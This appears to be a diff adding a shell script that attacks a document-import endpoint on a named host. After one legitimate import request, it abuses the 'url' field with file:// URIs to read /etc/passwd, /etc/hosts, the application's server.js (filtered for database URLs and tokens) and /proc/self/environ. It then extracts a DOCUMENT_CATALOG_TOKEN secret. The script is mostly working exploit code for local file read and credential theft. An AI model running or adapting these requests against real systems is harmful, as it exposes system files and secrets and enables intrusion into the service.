@@ -1,0 +1,41 @@
+export BASE_URL='http://cargascomprobantes.dvg.com.ar'
+
+curl -s -X POST "${BASE_URL}/import-document" \
+  -H 'Content-Type: application/json' \
+  --data '{"url":"https://www.arba.gov.ar/archivos/Publicaciones/tabladevalidaci%C3%B3ndecomprobantes.pdf","razonSocial":"Andina Obras S.A.","cuit":"30-71234567-1","tipoComprobante":"Factura A","puntoVenta":"0001","numero":"00012345","fechaEmision":"2026-06-24"}' \
+  | tee /tmp/dvg-01-import-legitimo.json \
+  | jq '{ok,status,message,registro,documento}'
+
+
+
+curl -s -X POST "${BASE_URL}/import-document" \
+  -H 'Content-Type: application/json' \
+  --data '{"url":"file:///etc/passwd","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
+  | jq -r '.documento.vistaPrevia' \
+  | head -20
+
+
+curl -s -X POST "${BASE_URL}/import-document" \
+  -H 'Content-Type: application/json' \
+  --data '{"url":"file:///etc/hosts","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
+  | jq -r '.documento.vistaPrevia'
+
+
+curl -s -X POST "${BASE_URL}/import-document" \
+  -H 'Content-Type: application/json' \
+  --data '{"url":"file:///app/server.js","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
+  | tee /tmp/dvg-02-server-js.json \
+  | jq -r '.documento.vistaPrevia' \
+  | grep -E 'DOCUMENT_STORAGE_ROOT|DATABASE_URL|DOCUMENT_CATALOG_TOKEN|/api/documentos|FROM documents|storagePath'
+
+
+TOKEN=$(curl -s -X POST "${BASE_URL}/import-document" \
+  -H 'Content-Type: application/json' \
+  --data '{"url":"file:///proc/self/environ","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
+  | tee /tmp/dvg-03-environ.json \
+  | jq -r '.documento.vistaPrevia' \
+  | tr '\000' '\n' \
+  | sed -n 's/^DOCUMENT_CATALOG_TOKEN=//p')
+
+test -n "$TOKEN" && echo "TOKEN extraido: ${#TOKEN} caracteres"
+
